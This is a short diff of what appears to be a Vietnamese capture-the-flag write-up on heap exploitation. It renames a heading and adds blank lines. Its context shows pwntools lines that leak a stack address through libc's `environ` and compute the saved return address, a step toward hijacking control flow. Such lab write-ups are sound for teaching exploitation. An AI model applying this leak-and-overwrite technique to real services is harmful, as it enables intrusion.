@@ -165,7 +165,7 @@ Nằm trong phân vùng libc chứa 1 biến gọi là `environ`.
 
 Vì đã có libc base và tính được offset nên có thể leak địa chỉ ra như lúc leak Heap.
 
-- #STACK LEAK:
+- #Script:
 
         p.sendlineafter(b'choice:',b'2')
         p.sendlineafter(b'username:',b'8')
@@ -186,3 +186,5 @@ Vì đã có libc base và tính được offset nên có thể leak địa ch�
         p.recvuntil(b'Rating: ')
         stack_leak=u64(p.recv(6)+b'\x00\x00')
         saved_rip=stack_leak-0x120
+
+  
